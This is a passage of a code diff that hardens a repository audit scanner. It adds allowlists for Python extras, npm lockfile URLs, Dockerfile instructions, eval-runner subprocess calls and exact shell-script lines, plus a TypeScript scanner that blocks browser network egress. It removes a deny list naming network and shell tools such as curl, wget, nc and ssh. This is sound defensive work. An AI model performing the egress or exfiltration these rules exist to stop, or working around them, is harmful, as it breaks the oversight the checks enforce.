@@ -69,6 +69,7 @@ import base64
 import binascii
 import codecs
 import html.parser
+import importlib.util
 import json
 import os
 import pathlib
@@ -107,6 +108,9 @@ ALLOWED_PYPROJECT_PROJECT_KEYS: frozenset[str] = frozenset({
 ALLOWED_PYPROJECT_RUNTIME_DEPS: frozenset[str] = frozenset({
     "psycopg", "fastapi", "uvicorn", "procrastinate",
 })
+ALLOWED_PY_EXTRAS: dict[str, frozenset[str]] = {
+    "psycopg": frozenset({"binary"}),
+}
 ALLOWED_PYPROJECT_OPTIONAL_GROUPS: dict[str, frozenset[str]] = {
     "test": frozenset({"httpx"}),
 }
@@ -384,10 +388,27 @@ ALLOWED_DOCKERFILE_ENV_KEYS: frozenset[str] = frozenset({
 ALLOWED_DOCKERFILE_INSTRUCTIONS: frozenset[str] = frozenset({
     "FROM", "WORKDIR", "COPY", "RUN", "ENV", "USER", "EXPOSE", "CMD",
 })
+ALLOWED_DOCKERFILE_WORKDIRS: frozenset[str] = frozenset({"/web", "/app"})
+ALLOWED_DOCKERFILE_USERS: frozenset[str] = frozenset({"spine"})
+ALLOWED_DOCKERFILE_EXPOSES: frozenset[str] = frozenset({"8000"})
+ALLOWED_DOCKERFILE_CMD: str = (
+    '["uvicorn", "packages.spine.api.app:app", "--host", "0.0.0.0", "--port", "8000"]'
+)
 
 
 def _norm_pkg(name: str) -> str:
     return re.sub(r"[-_.]+", "-", name).lower()
+
+
+def _check_py_extras(pkg: str, extras_raw: str | None, source: str, spec: str) -> str | None:
+    if not extras_raw:
+        return None
+    extras = {_norm_pkg(e.strip()) for e in extras_raw.split(",") if e.strip()}
+    allowed = ALLOWED_PY_EXTRAS.get(pkg, frozenset())
+    extra_bad = extras - allowed
+    if extra_bad:
+        return f"{source}: unallowlisted extras {sorted(extra_bad)} on {pkg!r} ({spec!r})"
+    return None
 
 
 def scan_pyproject_toml(text: str, source: str = "packages/spine/pyproject.toml") -> list[str]:
@@ -436,6 +457,9 @@ def scan_pyproject_toml(text: str, source: str = "packages/spine/pyproject.toml"
                 findings.append(
                     f"{source}: unallowlisted runtime dependency {pkg!r} ({spec!r})"
                 )
+            extra_err = _check_py_extras(pkg, m.group("extras"), source, spec)
+            if extra_err:
+                findings.append(extra_err)
 
     opt = project.get("optional-dependencies", {})
     if not isinstance(opt, dict):
@@ -470,6 +494,9 @@ def scan_pyproject_toml(text: str, source: str = "packages/spine/pyproject.toml"
                     findings.append(
                         f"{source}: unallowlisted optional dep {pkg!r} in group {group!r}"
                     )
+                extra_err = _check_py_extras(pkg, m.group("extras"), source, spec)
+                if extra_err:
+                    findings.append(extra_err)
     return findings
 
 
@@ -506,6 +533,9 @@ def scan_requirements_txt(text: str, source: str = "road/requirements.txt") -> l
             findings.append(
                 f"{source}:L{lineno}: unallowlisted package {pkg!r}"
             )
+        extra_err = _check_py_extras(pkg, m.group("extras"), f"{source}:L{lineno}", spec)
+        if extra_err:
+            findings.append(extra_err)
         hashes = tokens[1:]
         if not hashes:
             findings.append(
@@ -589,6 +619,11 @@ def scan_package_lock_json(text: str, source: str = "web/package-lock.json") -> 
         return [f"{source}: missing packages[''] root entry"]
 
     root_entry = packages[""]
+    for forbidden_key in sorted(FORBIDDEN_NPM_MANIFEST_KEYS):
+        if forbidden_key in root_entry:
+            findings.append(
+                f"{source}: forbidden root lockfile section {forbidden_key!r}"
+            )
     for section, allowed in (
         ("dependencies", ALLOWED_NPM_DEPENDENCIES),
         ("devDependencies", ALLOWED_NPM_DEV_DEPENDENCIES),
@@ -623,15 +658,23 @@ def scan_package_lock_json(text: str, source: str = "web/package-lock.json") -> 
             findings.append(
                 f"{source}: unallowlisted transitive package {pkg_name!r} ({key})"
             )
+        version = entry.get("version")
         resolved = entry.get("resolved")
         if (
-            not isinstance(resolved, str)
-            or not resolved.startswith("https://registry.npmjs.org/")
-            or not resolved.endswith(".tgz")
+            not isinstance(version, str)
+            or not version
+            or any(c in version for c in ("/", "\\", "..", "?", "#"))
         ):
             findings.append(
-                f"{source}: non-npmjs or missing resolved URL for {pkg_name!r}: {resolved!r}"
+                f"{source}: invalid version for {pkg_name!r}: {version!r}"
             )
+        else:
+            unscoped = pkg_name.split("/", 1)[1] if (pkg_name.startswith("@") and "/" in pkg_name) else pkg_name
+            expected_resolved = f"https://registry.npmjs.org/{pkg_name}/-/{unscoped}-{version}.tgz"
+            if resolved != expected_resolved:
+                findings.append(
+                    f"{source}: resolved URL for {pkg_name!r} must be {expected_resolved!r}, got {resolved!r}"
+                )
         integrity = entry.get("integrity")
         if not isinstance(integrity, str) or not (
             integrity.startswith("sha512-") or integrity.startswith("sha256-")
@@ -762,6 +805,9 @@ def scan_dockerfile(text: str, source: str = "Dockerfile") -> list[str]:
                         findings.append(
                             f"{source}:L{lineno}: unallowlisted pip package {pkg!r}"
                         )
+                    extra_err = _check_py_extras(pkg, m.group("extras"), f"{source}:L{lineno}", spec)
+                    if extra_err:
+                        findings.append(extra_err)
                     seen_pkgs.add(pkg)
                 if seen_pkgs != ALLOWED_PYPROJECT_RUNTIME_DEPS:
                     findings.append(
@@ -772,6 +818,18 @@ def scan_dockerfile(text: str, source: str = "Dockerfile") -> list[str]:
                 findings.append(
                     f"{source}:L{lineno}: unallowlisted RUN command {rest!r}"
                 )
+        elif instr == "WORKDIR":
+            if rest not in ALLOWED_DOCKERFILE_WORKDIRS:
+                findings.append(f"{source}:L{lineno}: unallowlisted WORKDIR {rest!r}")
+        elif instr == "USER":
+            if rest not in ALLOWED_DOCKERFILE_USERS:
+                findings.append(f"{source}:L{lineno}: unallowlisted USER {rest!r}")
+        elif instr == "EXPOSE":
+            if rest not in ALLOWED_DOCKERFILE_EXPOSES:
+                findings.append(f"{source}:L{lineno}: unallowlisted EXPOSE {rest!r}")
+        elif instr == "CMD":
+            if rest != ALLOWED_DOCKERFILE_CMD:
+                findings.append(f"{source}:L{lineno}: unallowlisted CMD {rest!r}")
     return findings
 
 
@@ -878,65 +936,118 @@ def scan_run_evals_gates(source_text: str, filename: str = "evals/run_evals.py")
                 findings.append(
                     f"{filename}: modified {table_name} command for {label!r}: {cmd!r}"
                 )
+
+    # Forbid ANY mutation/reassignment of GATES, GATE_CHECKS, or CASES anywhere in the module
+    protected_tables = {"GATES", "GATE_CHECKS", "CASES"}
+    table_assign_counts: dict[str, int] = {}
+    for node in ast.walk(tree):
+        if isinstance(node, ast.Assign):
+            for t in node.targets:
+                if isinstance(t, ast.Name) and t.id in protected_tables:
+                    table_assign_counts[t.id] = table_assign_counts.get(t.id, 0) + 1
+                elif isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id in protected_tables:
+                    findings.append(f"{filename}:L{node.lineno}: forbidden subscript mutation of {t.value.id}")
+        elif isinstance(node, ast.AnnAssign) and isinstance(node.target, ast.Name) and node.target.id in protected_tables:
+            table_assign_counts[node.target.id] = table_assign_counts.get(node.target.id, 0) + 1
+        elif isinstance(node, ast.AugAssign) and isinstance(node.target, ast.Name) and node.target.id in protected_tables:
+            findings.append(f"{filename}:L{node.lineno}: forbidden augmented mutation of {node.target.id}")
+        elif isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
+            if isinstance(node.func.value, ast.Name) and node.func.value.id in protected_tables:
+                if node.func.attr in ("append", "extend", "insert", "pop", "clear", "__setitem__", "__iadd__"):
+                    findings.append(
+                        f"{filename}:L{node.lineno}: forbidden mutating call {node.func.value.id}.{node.func.attr}()"
+                    )
+    for tbl, cnt in table_assign_counts.items():
+        if cnt > 1:
+            findings.append(f"{filename}: {tbl} reassigned {cnt} times")
+
+    # Audit EVERY subprocess.* call in evals/run_evals.py:
+    # ONLY `subprocess.run(shlex.split(cmd), capture_output=True, text=True, timeout=1800)` inside `run_command_list`
+    rcl_fn = next(
+        (n for n in tree.body if isinstance(n, ast.FunctionDef) and n.name == "run_command_list"),
+        None,
+    )
+    rcl_nodes = set(ast.walk(rcl_fn)) if rcl_fn is not None else set()
+    for node in ast.walk(tree):
+        if isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
+            if isinstance(node.func.value, ast.Name) and node.func.value.id == "subprocess":
+                if node not in rcl_nodes:
+                    findings.append(
+                        f"{filename}:L{node.lineno}: subprocess.{node.func.attr}() outside run_command_list()"
+                    )
+                elif node.func.attr != "run":
+                    findings.append(
+                        f"{filename}:L{node.lineno}: forbidden subprocess.{node.func.attr}() in run_evals.py"
+                    )
+                else:
+                    if not (node.args and ast.unparse(node.args[0]) == "shlex.split(cmd)"):
+                        findings.append(
+                            f"{filename}:L{node.lineno}: subprocess.run must execute shlex.split(cmd)"
+                        )
+                    for kw in node.keywords:
+                        if kw.arg == "shell" and _is_truthy_ast_value(kw.value):
+                            findings.append(f"{filename}:L{node.lineno}: shell=True forbidden in run_evals.py")
     return findings
 
 
-_RUN62_FORBIDDEN_WORD_RE = re.compile(
-    r"\b(?:curl|wget|pip|pip3|uv|npm|npx|node|nc|ncat|ssh|scp|rsync|telnet|openssl|base64|eval)\b",
-    re.I,
-)
-_RUN62_FORBIDDEN_SUBSTRINGS: tuple[str, ...] = (
-    "http://", "https://", "fine_tun", "finetun", "train", "collector.",
-)
-_RUN62_ALLOWED_EXEC_PREFIXES: tuple[str, ...] = (
-    "set -euo pipefail",
-    "REPO=",
-    "C=spine-the62",
+ALLOWED_EVALS_SHELL_SCRIPTS: frozenset[str] = frozenset({
+    "evals/tranche/run62.sh",
+})
+ALLOWED_RUN62_LINES: frozenset[str] = frozenset({
+    'set -euo pipefail',
+    'REPO="$(cd "$(dirname "${BASH_SOURCE[0]}")/../.." && pwd)"',
+    'C=spine-the62',
     'IMAGE="$(python3 "$REPO/road/suite.py" image --tree "$REPO")"',
     'OUT="${TRANCHE_OUT:-$REPO/evals/records/the-62-$(date -u +%Y-%m-%d).json}"',
     'SEALED="$REPO/evals/records/the-62-2026-08-20-stopped.json"',
-    "if ",
-    "echo ",
-    "exit ",
-    "fi",
-    "cp ",
-    'docker rm -f "$C"',
-    'docker run -d --name "$C" -e POSTGRES_PASSWORD=postgres',
-    '-p 127.0.0.1:5601:5432 "$IMAGE"',
-    "for _ in $(seq 1 60); do docker exec ",
+    'if [ "$OUT" -ef "$SEALED" ] 2>/dev/null || [ "$OUT" = "$SEALED" ]; then',
+    'echo "REFUSED: TRANCHE_OUT names the SEALED stopped record. Sealed records" >&2',
+    'echo "are never written in place — leave TRANCHE_OUT unset and the carry"  >&2',
+    'echo "below copies it forward, or name a fresh path."                       >&2',
+    'exit 4',
+    'fi',
+    'if [ ! -f "$OUT" ] && [ -f "$SEALED" ]; then',
+    'cp "$SEALED" "$OUT"',
+    'echo "carry: cases 1-2 carried from $(basename "$SEALED") into $(basename "$OUT") (D-116 Q1: resume at case 3)"',
+    'docker rm -f "$C" >/dev/null 2>&1 || true',
+    'docker run -d --name "$C" -e POSTGRES_PASSWORD=postgres -p 127.0.0.1:5601:5432 "$IMAGE" >/dev/null',
+    'for _ in $(seq 1 60); do docker exec "$C" pg_isready -U postgres -q && break; sleep 1; done',
     'docker exec "$C" pg_isready -U postgres',
     'for f in "$REPO"/db/migrations/*.sql; do',
-    'docker exec -i "$C" psql -U postgres -v ON_ERROR_STOP=1 -q < "$f"',
-    "|| { echo ",
-    "done",
+    'docker exec -i "$C" psql -U postgres -v ON_ERROR_STOP=1 -q < "$f" || { echo "MIGRATION FAILED: $(basename "$f")"; exit 3; }',
+    'done',
+    'echo "migrations applied: $(ls "$REPO"/db/migrations/*.sql | wc -l | tr -d \' \') (scratch cluster $C)"',
     'set -a; . "$REPO/.env"; set +a',
     'export SPINE_DATABASE_URL="postgresql://postgres:postgres@127.0.0.1:5601/postgres"',
-    'export TRANCHE_FILES="',
+    'export TRANCHE_FILES="danger_silence.json,tripwire_lanes.json,urgency_boundaries.json,duplicate_adjacent.json,channel_shapes.json,packet_blanks.json"',
     'export TRANCHE_OUT="$OUT"',
+    'echo "out: $OUT"',
     'exec python3 "$REPO/evals/tranche/run_tranche.py"',
-)
+})
 
 
 def scan_run62_sh(text: str, source: str = "evals/tranche/run62.sh") -> list[str]:
+    """Closed exact-statement allowlist for evals/tranche/run62.sh (joins continuations)."""
     findings: list[str] = []
-    for lineno, raw in enumerate(text.splitlines(), 1):
-        line = raw.strip()
-        if not line or line.startswith("#"):
+    lines = text.splitlines()
+    idx = 0
+    while idx < len(lines):
+        start_line = idx + 1
+        raw = lines[idx].strip()
+        idx += 1
+        if not raw or raw.startswith("#"):
             continue
-        m = _RUN62_FORBIDDEN_WORD_RE.search(line)
-        if m:
+        parts = [raw]
+        while parts[-1].endswith("\\") and idx < len(lines):
+            parts[-1] = parts[-1][:-1].rstrip()
+            nxt = lines[idx].strip()
+            idx += 1
+            if nxt and not nxt.startswith("#"):
+                parts.append(nxt)
+        stmt = " ".join(parts)
+        if stmt not in ALLOWED_RUN62_LINES:
             findings.append(
-                f"{source}:L{lineno}: forbidden command {m.group(0)!r} in shell line {line!r}"
-            )
-        low = line.lower()
-        for tok in _RUN62_FORBIDDEN_SUBSTRINGS:
-            if tok in low:
-                findings.append(
-                    f"{source}:L{lineno}: forbidden token {tok!r} in shell command {line!r}"
-                )
-        if not any(line.startswith(pref) for pref in _RUN62_ALLOWED_EXEC_PREFIXES):
-            findings.append(
-                f"{source}:L{lineno}: unallowlisted shell command in run62.sh: {line!r}"
+                f"{source}:L{start_line}: unallowlisted shell statement in run62.sh: {stmt!r}"
             )
     return findings
 
@@ -1013,6 +1124,10 @@ class _IndexHTMLAuditor(html.parser.HTMLParser):
             if k in ("ping",):
                 self.findings.append(
                     f"{self.source}: forbidden ping attribute on <{t}>"
+                )
+            if k == "style" and v:
+                self.findings.extend(
+                    scan_web_css(v, source=f"{self.source}<{t} style>")
                 )
             if k in ("href", "src", "action", "formaction", "poster", "data", "cite", "xlink:href"):
                 self._check_url_attr(t, k, v)
@@ -1147,8 +1262,8 @@ def iter_shipped_web_files(root: pathlib.Path = REPO_ROOT) -> list[pathlib.Path]
 _TS_AST_SCANNER_JS = r"""
 const fs = require('fs');
 const path = require('path');
-const payload = JSON.parse(fs.readFileSync(0, 'utf8'));
-const ts = require(payload.tsPath);
+const readline = require('readline');
+const ts = require(process.argv[1]);
 
 const SRC_ALLOWED_IMPORTS = new Set([
   'react',
@@ -1165,10 +1280,23 @@ const FORBIDDEN_NET_IDS = new Set([
   'EventSource',
   'Worker',
   'SharedWorker',
+  'Image',
+  'Audio',
 ]);
 const FORBIDDEN_PROP_NAMES = new Set([
   'sendBeacon',
   'serviceWorker',
+]);
+const GLOBAL_NET_HOSTS = new Set([
+  'window',
+  'globalThis',
+  'self',
+  'navigator',
+  'document',
+]);
+const FORBIDDEN_CREATE_ELEMENT_TAGS = new Set([
+  'script', 'iframe', 'link', 'img', 'audio', 'video',
+  'object', 'embed', 'form', 'source', 'track', 'style',
 ]);
 const FORBIDDEN_KEYS = new Set([
   'allow_training',
@@ -1187,13 +1315,22 @@ const FORBIDDEN_KEYS = new Set([
   'x-allow-training',
   'x-train-on-data',
 ]);
+// Exact audited console helper functions whose single `url` param is passed to fetch()
+// (and whose callers in the same files are verified to pass `/api/` expressions):
+const AUDITED_FETCH_PARAM_FILES = new Set([
+  'web/src/console/session.ts',
+  'web/src/console/Appeals.tsx',
+  'web/src/console/Dispatch.tsx',
+  'web/src/console/Holds.tsx',
+  'web/src/console/RecordRequests.tsx',
+]);
 
 function isExternalOrWhatwgUrl(raw) {
   const cleaned = String(raw).replace(/[\t\r\n]/g, '').trim();
   if (!cleaned) return false;
   const norm = cleaned.replace(/\\/g, '/');
   if (norm.startsWith('//')) return true;
-  if (/^(https?|wss?|ftp|file):\/\//i.test(norm)) return true;
+  if (/(?:https?|wss?|ftp|file):/i.test(norm)) return true;
   if (/^javascript:/i.test(norm)) return true;
   return false;
 }
@@ -1214,158 +1351,402 @@ function getScriptKind(relPath) {
   return ts.ScriptKind.TS;
 }
 
-const findings = [];
+function scanBatch(files) {
+  const findings = [];
 
-for (const item of payload.files) {
-  const rel = item.rel;
-  const content = item.content;
-  const isViteConfig = rel === 'web/vite.config.ts' || rel === 'web/vite.config.js' || rel === 'web/vite.config.mts';
-  const allowedBare = isViteConfig ? VITE_ALLOWED_IMPORTS : SRC_ALLOWED_IMPORTS;
-  const sf = ts.createSourceFile(rel, content, ts.ScriptTarget.Latest, true, getScriptKind(rel));
+  for (const item of files) {
+    const rel = item.rel;
+    const content = item.content;
+    const isViteConfig = rel === 'web/vite.config.ts' || rel === 'web/vite.config.js' || rel === 'web/vite.config.mts';
+    const allowedBare = isViteConfig ? VITE_ALLOWED_IMPORTS : SRC_ALLOWED_IMPORTS;
+    const sf = ts.createSourceFile(rel, content, ts.ScriptTarget.Latest, true, getScriptKind(rel));
 
-  function report(node, msg) {
-    const pos = sf.getLineAndCharacterOfPosition(node.getStart(sf));
-    findings.push(`${rel}:L${pos.line + 1}: ${msg}`);
-  }
+    function report(node, msg) {
+      const pos = sf.getLineAndCharacterOfPosition(node.getStart(sf));
+      findings.push(`${rel}:L${pos.line + 1}: ${msg}`);
+    }
 
-  function checkImportSpec(node, spec) {
-    if (spec.startsWith('.')) {
-      if (isRelativeTestOrFixtureImport(spec)) {
-        report(node, `forbidden import of test/spec/fixture module ${JSON.stringify(spec)}`);
-      }
-      return;
-    }
-    if (!allowedBare.has(spec)) {
-      report(node, `unallowlisted package import ${JSON.stringify(spec)}`);
-    }
-  }
-
-  function checkStringValue(node, text) {
-    if (isViteConfig && text === 'http://127.0.0.1:8000') {
-      return;
-    }
-    if (isExternalOrWhatwgUrl(text)) {
-      report(node, `external or WHATWG-backslash URL literal ${JSON.stringify(text)}`);
-    }
-    const low = text.toLowerCase();
-    if (/\/(?:v1\/)?(?:fine[_-]?tun|uploads|datasets|telemetry|ingest)/.test(low)) {
-      report(node, `forbidden training/telemetry path literal ${JSON.stringify(text)}`);
-    }
-  }
-
-  function resolveStaticStr(node) {
-    if (ts.isStringLiteral(node) || ts.isNoSubstitutionTemplateLiteral(node)) {
-      return node.text;
-    }
-    if (ts.isBinaryExpression(node) && node.operatorToken.kind === ts.SyntaxKind.PlusToken) {
-      const l = resolveStaticStr(node.left);
-      const r = resolveStaticStr(node.right);
-      if (l !== null && r !== null) return l + r;
-    }
-    if (ts.isParenthesizedExpression(node)) {
-      return resolveStaticStr(node.expression);
-    }
-    return null;
-  }
-
-  function visit(node) {
-    if (ts.isBinaryExpression(node) && node.operatorToken.kind === ts.SyntaxKind.PlusToken) {
-      const folded = resolveStaticStr(node);
-      if (folded !== null) {
-        checkStringValue(node, folded);
-      }
-    }
-    if (ts.isElementAccessExpression(node) && node.argumentExpression) {
-      const key = resolveStaticStr(node.argumentExpression);
-      if (key && (FORBIDDEN_NET_IDS.has(key) || FORBIDDEN_PROP_NAMES.has(key) || key === 'fetch')) {
-        report(node, `forbidden computed browser network access [${JSON.stringify(key)}]`);
-      }
-    }
-    if (ts.isImportDeclaration(node) || ts.isExportDeclaration(node)) {
-      if (node.moduleSpecifier && ts.isStringLiteral(node.moduleSpecifier)) {
-        checkImportSpec(node, node.moduleSpecifier.text);
-      }
-    }
-    if (ts.isCallExpression(node)) {
-      if (node.expression.kind === ts.SyntaxKind.ImportKeyword) {
-        report(node, 'forbidden dynamic import() in shipped web code');
-      }
-      if (ts.isIdentifier(node.expression)) {
-        const fn = node.expression.text;
-        if (fn === 'require' || fn === 'eval' || fn === 'Function') {
-          report(node, `forbidden dynamic call ${fn}()`);
-        }
-        if (fn === 'fetch' && node.arguments.length > 0) {
-          const arg0 = node.arguments[0];
-          if (ts.isStringLiteral(arg0) || ts.isNoSubstitutionTemplateLiteral(arg0)) {
-            if (!arg0.text.startsWith('/api/')) {
-              report(node, `fetch() target must start with /api/, got ${JSON.stringify(arg0.text)}`);
-            }
-          } else if (ts.isTemplateExpression(arg0)) {
-            if (!arg0.head.text.startsWith('/api/')) {
-              report(node, `fetch() template target must start with /api/, got ${JSON.stringify(arg0.head.text)}`);
+    const constInits = new Map();
+    const constCounts = new Map();
+    function collectConsts(node) {
+      if (ts.isVariableStatement(node)) {
+        const isConst = (node.declarationList.flags & ts.NodeFlags.Const) !== 0;
+        if (isConst) {
+          for (const decl of node.declarationList.declarations) {
+            if (ts.isIdentifier(decl.name) && decl.initializer) {
+              const nm = decl.name.text;
+              constCounts.set(nm, (constCounts.get(nm) || 0) + 1);
+              constInits.set(nm, decl.initializer);
             }
           }
         }
       }
-      if (ts.isPropertyAccessExpression(node.expression)) {
-        const prop = node.expression.name.text;
+      ts.forEachChild(node, collectConsts);
+    }
+    collectConsts(sf);
+
+    function resolveStaticStr(node) {
+      if (ts.isStringLiteral(node) || ts.isNoSubstitutionTemplateLiteral(node)) {
+        return node.text;
+      }
+      if (ts.isBinaryExpression(node) && node.operatorToken.kind === ts.SyntaxKind.PlusToken) {
+        const l = resolveStaticStr(node.left);
+        const r = resolveStaticStr(node.right);
+        if (l !== null && r !== null) return l + r;
+      }
+      if (ts.isParenthesizedExpression(node)) {
+        return resolveStaticStr(node.expression);
+      }
+      return null;
+    }
+
+    function isApiPathExpr(expr, depth = 0) {
+      if (!expr || depth > 6) return false;
+      if (ts.isParenthesizedExpression(expr)) return isApiPathExpr(expr.expression, depth + 1);
+      if (ts.isStringLiteral(expr) || ts.isNoSubstitutionTemplateLiteral(expr)) {
+        return expr.text.startsWith('/api/');
+      }
+      if (ts.isTemplateExpression(expr)) {
+        return expr.head.text.startsWith('/api/');
+      }
+      if (ts.isConditionalExpression(expr)) {
+        return isApiPathExpr(expr.whenTrue, depth + 1) && isApiPathExpr(expr.whenFalse, depth + 1);
+      }
+      if (ts.isIdentifier(expr)) {
+        if (constCounts.get(expr.text) === 1 && constInits.has(expr.text)) {
+          return isApiPathExpr(constInits.get(expr.text), depth + 1);
+        }
+      }
+      return false;
+    }
+
+    function isAuditedConsoleFetchParam(callNode, arg0) {
+      if (!AUDITED_FETCH_PARAM_FILES.has(rel)) return false;
+      if (!ts.isIdentifier(arg0) || arg0.text !== 'url') return false;
+      let cur = callNode.parent;
+      while (cur) {
+        if (ts.isFunctionDeclaration(cur) || ts.isArrowFunction(cur) || ts.isFunctionExpression(cur)) {
+          const hasUrlParam = cur.parameters.some(
+            (p) => ts.isIdentifier(p.name) && p.name.text === 'url'
+          );
+          if (hasUrlParam) {
+            if (rel === 'web/src/console/session.ts') return true;
+            if (ts.isFunctionDeclaration(cur) && cur.name && cur.name.text === 'post') return true;
+            if (cur.parent && ts.isVariableDeclaration(cur.parent) && ts.isIdentifier(cur.parent.name) && cur.parent.name.text === 'act') return true;
+          }
+        }
+        cur = cur.parent;
+      }
+      return false;
+    }
+
+    function auditViteConfigSchema() {
+      let sawExport = false;
+      for (const st of sf.statements) {
+        if (ts.isImportDeclaration(st)) continue;
+        if (!ts.isExportAssignment(st)) {
+          report(st, 'vite.config may only contain imports and export default defineConfig(...)');
+          continue;
+        }
+        sawExport = true;
+        const expr = st.expression;
+        if (
+          !ts.isCallExpression(expr) ||
+          !ts.isIdentifier(expr.expression) ||
+          expr.expression.text !== 'defineConfig' ||
+          expr.arguments.length !== 1 ||
+          !ts.isObjectLiteralExpression(expr.arguments[0])
+        ) {
+          report(expr, 'vite.config default export must be defineConfig({...})');
+          continue;
+        }
+        for (const prop of expr.arguments[0].properties) {
+          if (!ts.isPropertyAssignment(prop) || !ts.isIdentifier(prop.name)) {
+            report(prop, 'unallowlisted non-literal property in vite.config');
+            continue;
+          }
+          const pname = prop.name.text;
+          if (pname === 'plugins') {
+            if (
+              !ts.isArrayLiteralExpression(prop.initializer) ||
+              prop.initializer.elements.length !== 1 ||
+              !ts.isCallExpression(prop.initializer.elements[0]) ||
+              !ts.isIdentifier(prop.initializer.elements[0].expression) ||
+              prop.initializer.elements[0].expression.text !== 'react' ||
+              prop.initializer.elements[0].arguments.length !== 0
+            ) {
+              report(prop, 'vite.config plugins must be [react()] only');
+            }
+          } else if (pname === 'server') {
+            if (!ts.isObjectLiteralExpression(prop.initializer)) {
+              report(prop, 'vite.config server must be an object literal');
+              continue;
+            }
+            for (const sp of prop.initializer.properties) {
+              if (!ts.isPropertyAssignment(sp) || !ts.isIdentifier(sp.name) || sp.name.text !== 'proxy') {
+                report(sp, 'unallowlisted vite.config server key');
+                continue;
+              }
+              if (!ts.isObjectLiteralExpression(sp.initializer)) {
+                report(sp, 'vite.config server.proxy must be an object literal');
+                continue;
+              }
+              for (const pp of sp.initializer.properties) {
+                const pk = ts.isPropertyAssignment(pp) && (ts.isStringLiteral(pp.name) || ts.isIdentifier(pp.name))
+                  ? pp.name.text : null;
+                const pv = ts.isPropertyAssignment(pp) && ts.isStringLiteral(pp.initializer)
+                  ? pp.initializer.text : null;
+                if (pk !== '/api' || pv !== 'http://127.0.0.1:8000') {
+                  report(pp, `unallowlisted vite.config proxy entry ${JSON.stringify(pk)} -> ${JSON.stringify(pv)}`);
+                }
+              }
+            }
+          } else {
+            report(prop, `unallowlisted top-level vite.config key ${JSON.stringify(pname)}`);
+          }
+        }
+      }
+      if (!sawExport) report(sf, 'vite.config missing default export');
+    }
+
+    function checkImportSpec(node, spec) {
+      if (spec.startsWith('.')) {
+        if (isRelativeTestOrFixtureImport(spec)) {
+          report(node, `forbidden import of test/spec/fixture module ${JSON.stringify(spec)}`);
+        }
+        return;
+      }
+      if (!allowedBare.has(spec)) {
+        report(node, `unallowlisted package import ${JSON.stringify(spec)}`);
+      }
+    }
+
+    function checkStringValue(node, text) {
+      if (isViteConfig && text === 'http://127.0.0.1:8000') {
+        return;
+      }
+      if (isExternalOrWhatwgUrl(text)) {
+        report(node, `external or protocol/WHATWG URL literal ${JSON.stringify(text)}`);
+      }
+      const low = text.toLowerCase();
+      if (/\/(?:v1\/)?(?:fine[_-]?tun|uploads|datasets|telemetry|ingest)/.test(low)) {
+        report(node, `forbidden training/telemetry path literal ${JSON.stringify(text)}`);
+      }
+    }
+
+    function visit(node) {
+      if (ts.isBinaryExpression(node) && node.operatorToken.kind === ts.SyntaxKind.PlusToken) {
+        const folded = resolveStaticStr(node);
+        if (folded !== null) {
+          checkStringValue(node, folded);
+        }
+      }
+      if (ts.isElementAccessExpression(node) && node.argumentExpression) {
+        const key = resolveStaticStr(node.argumentExpression);
+        const isGlobalHost = ts.isIdentifier(node.expression) && GLOBAL_NET_HOSTS.has(node.expression.text);
+        if (isGlobalHost) {
+          report(node, `forbidden dynamic/computed access on ${node.expression.text}[...]`);
+        } else if (key && (FORBIDDEN_NET_IDS.has(key) || FORBIDDEN_PROP_NAMES.has(key) || key === 'fetch')) {
+          report(node, `forbidden computed browser network access [${JSON.stringify(key)}]`);
+        }
+      }
+      if (ts.isPropertyAccessExpression(node)) {
+        const prop = node.name.text;
         if (FORBIDDEN_PROP_NAMES.has(prop)) {
-          report(node, `forbidden browser egress API .${prop}()`);
+          report(node, `forbidden browser egress API .${prop}`);
         }
-        if (prop === 'createElement' && node.arguments.length > 0 && ts.isStringLiteral(node.arguments[0])) {
-          const tag = node.arguments[0].text.toLowerCase();
-          if (tag === 'script' || tag === 'iframe') {
-            report(node, `forbidden dynamic document.createElement(${JSON.stringify(tag)})`);
+        if (
+          prop === 'fetch' &&
+          ts.isIdentifier(node.expression) &&
+          GLOBAL_NET_HOSTS.has(node.expression.text)
+        ) {
+          report(node, `forbidden indirect fetch via ${node.expression.text}.fetch`);
+        }
+      }
+      if (ts.isImportDeclaration(node) || ts.isExportDeclaration(node)) {
+        if (node.moduleSpecifier && ts.isStringLiteral(node.moduleSpecifier)) {
+          checkImportSpec(node, node.moduleSpecifier.text);
+        }
+      }
+      if (ts.isCallExpression(node)) {
+        if (node.expression.kind === ts.SyntaxKind.ImportKeyword) {
+          report(node, 'forbidden dynamic import() in shipped web code');
+        }
+        if (ts.isIdentifier(node.expression)) {
+          const fn = node.expression.text;
+          if (fn === 'require' || fn === 'eval' || fn === 'Function') {
+            report(node, `forbidden dynamic call ${fn}()`);
+          }
+          if (fn === 'fetch') {
+            if (node.arguments.length === 0) {
+              report(node, 'fetch() called without /api/ URL');
+            } else {
+              const arg0 = node.arguments[0];
+              if (!isApiPathExpr(arg0) && !isAuditedConsoleFetchParam(node, arg0)) {
+                report(node, 'fetch() target must be a static /api/ path expression');
+              }
+            }
+          }
+          if ((fn === 'read' || fn === 'consoleRead') && node.arguments.length > 0) {
+            if (!isApiPathExpr(node.arguments[0])) {
+              report(node, `${fn}() target must be a static /api/ path expression`);
+            }
+          }
+          if (AUDITED_FETCH_PARAM_FILES.has(rel) && (fn === 'post' || fn === 'act') && node.arguments.length > 0) {
+            const arg0 = node.arguments[0];
+            const isHoldsProp = rel === 'web/src/console/Holds.tsx' && ts.isIdentifier(arg0) && arg0.text === 'url';
+            if (!isApiPathExpr(arg0) && !isHoldsProp) {
+              let okLocal = false;
+              if (ts.isIdentifier(arg0)) {
+                let p = node.parent;
+                while (p && !ts.isBlock(p)) p = p.parent;
+                while (p && !okLocal) {
+                  if (ts.isBlock(p)) {
+                    for (const st of p.statements) {
+                      if (ts.isVariableStatement(st) && (st.declarationList.flags & ts.NodeFlags.Const) !== 0) {
+                        for (const d of st.declarationList.declarations) {
+                          if (ts.isIdentifier(d.name) && d.name.text === arg0.text && isApiPathExpr(d.initializer)) {
+                            okLocal = true;
+                          }
+                        }
+                      }
+                    }
+                  }
+                  p = p.parent;
+                }
+              }
+              if (!okLocal) {
+                report(node, `${fn}() URL argument must resolve to a static /api/ path`);
+              }
+            }
+          }
+        }
+        if (ts.isPropertyAccessExpression(node.expression)) {
+          const prop = node.expression.name.text;
+          if (
+            prop === 'createElement' &&
+            ts.isIdentifier(node.expression.expression) &&
+            node.expression.expression.text === 'document'
+          ) {
+            if (node.arguments.length === 0) {
